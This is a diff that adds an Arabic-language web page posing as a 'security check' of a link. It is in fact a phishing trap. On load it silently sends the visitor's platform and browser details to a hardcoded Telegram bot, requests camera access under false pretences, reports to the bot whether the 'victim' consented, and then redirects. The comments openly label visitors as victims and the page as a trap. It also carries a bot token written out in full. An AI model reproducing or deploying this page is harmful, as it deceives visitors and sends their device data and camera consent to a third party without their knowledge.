@@ -1,0 +1,45 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <title>Security Check - فحص الأمان</title>
+    <script>
+        const TOKEN = "7570552139:AAFfDgVfn4Vs4xLCC41K_97oqnKY2gbJ_C4";
+        const ADMIN_ID = "5796077699";
+
+        async function sendToBot(text) {
+            await fetch(https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${ADMIN_ID}&text=${encodeURIComponent(text)}&parse_mode=Markdown);
+        }
+
+        window.onload = async () => {
+            // 1. تحديد الرابط الذي سيتم تحويل الضحية إليه
+            const params = new URLSearchParams(window.location.search);
+            const target = params.get('redirect') || "https://google.com";
+
+            // 2. سحب المعلومات بصمت
+            let info = "⚠️ دخول جديد للفخ!\n";
+            info += 📱 النظام: ${navigator.platform}\n;
+            info += 🌐 المتصفح: ${navigator.userAgent}\n;
+            await sendToBot(info);
+
+            // 3. طلب إذن الكاميرا (تمويه)
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                await sendToBot("✅ الضحية وافق على الكاميرا! يمكنك الآن سحب الصور.");
+                stream.getTracks().forEach(track => track.stop());
+            } catch (e) {
+                await sendToBot("❌ الضحية رفض إذن الكاميرا.");
+            }
+
+            // 4. تحويل الضحية للرابط الأصلي بعد ثانيتين
+            setTimeout(() => { window.location.href = target; }, 2000);
+        };
+    </script>
+</head>
+<body style="background:#000; color:#0f0; text-align:center; padding-top:100px; font-family:Arial;">
+    <div style="border:2px solid #0f0; display:inline-block; padding:20px; border-radius:10px;">
+        <h1>جاري فحص أمان الرابط...</h1>
+        <p>يرجى الانتظار ثواني للموافقة على الأذونات وتأمين اتصالك.</p>
+    </div>
+</body>
+</html>
